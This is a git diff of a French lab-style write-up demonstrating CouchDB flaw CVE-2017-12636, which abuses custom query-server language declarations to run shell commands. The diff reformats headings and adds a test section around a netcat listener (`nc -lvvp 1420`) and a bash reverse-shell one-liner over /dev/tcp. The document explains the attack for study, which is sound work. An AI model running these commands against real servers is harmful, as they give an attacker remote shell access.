@@ -84,22 +84,22 @@ On va chercher à mettre en évidence cette faille via 3 modes :
 3) *Script python avec tentative de shell reverse*
 
 ### 0) Principe de la   Mise en place d'observateur : 
--   Mécanisme recherché  
+-   #### Mécanisme recherché  
 >   On cherche à détourner une fonctionnalité de *Couchdb*, qui autorise la définition de son propre language pour générer ses fonctions de base de données NoSQL *MAP/REDUCE*.
     Le principe de la faille 12636 est de détourner cette fonctionnalité, pour déclarer des taches "shell", et les executer lors de l'appel à ces fonctions.  
     (javascript, coffeescript, cmd ==> Commande shell)
     ![Language_declaré](./images/Declaration_language_BDD.PNG)
     Nous allons chercher à montrer que les commandes shell déclarées sont bien executées.
-- Console "CoucheDB" LogLevel info
+-   #### Console "CoucheDB" LogLevel info
     Dans la console de lancement de couchDB (via `Docker-compose up`, la configuration de lancement *couchDB* en mode `logLevel=info`,  permet d'avoir un retour sur les requetes, et le fonctionnement interne du container " COuchDB"
     ![ecoute](./images/Capture9_CouchDBLogLevel.PNG)
-- Mise en place d'un ****Port**** pour l'écoute    
+-   #### Mise en place d'un ****Port**** pour l'écoute    
     Sur un nouveau terminal, on lance la commande suivante:   
     `nc -lvvp 1420`  
     ![ecoute](./images/Capture6_EcoutePort1420.PNG)
     > Ce nouveau terminal sera à l'écoute du port `1420` sur la machine virtuel.
     
--   Vérification de la configuration de notre *VM*    
+-  #### Vérification de la configuration de notre *VM*    
     Avec la commande : `sudo netstat -tunlp`  
     ![SocketAnalyse](./images/Capture5_Analyse_Port_Communication.PNG)
     > On observe que le programme Python écoute le port 6080  
@@ -143,8 +143,11 @@ On se place dans le repertoire suivant et on lance `code .`
 '
 ### 3) Tentative script PYTHON avec une cible "reverse shell"
 Le principe du reserve shell est que l'assaillant est accès directement à une interface shell depuis son poste :
-
-La commande shell suivante sur la machine host : `sh -i >& /dev/tcp/0.0.0.0/1420 0>&1`, 
+![Explication reverse shell](./images/Netcat-reverse-shell.PNG)
+- Test entre 2 fenetres de commande shell :  
+    Sur une fenetre commande shell on lance la commande rappelée 
+    La commande shell suivante sur la machine host : `sh -i >& /dev/tcp/0.0.0.0/1420 0>&1`,
+     
 ouvre un accès shell, avec des commandes déclarées depuis l'adresse IP /port déclaré (ici 0.0.0.0/1420), mais executé sur la machine host.
 Un assaillant ayant introduit cette commande sur un serveur, et écoutant l'adresse déclaré pourra lancer depuis son poste, tout type de comamnde. 
 Exmple mis en place sur la VM : 
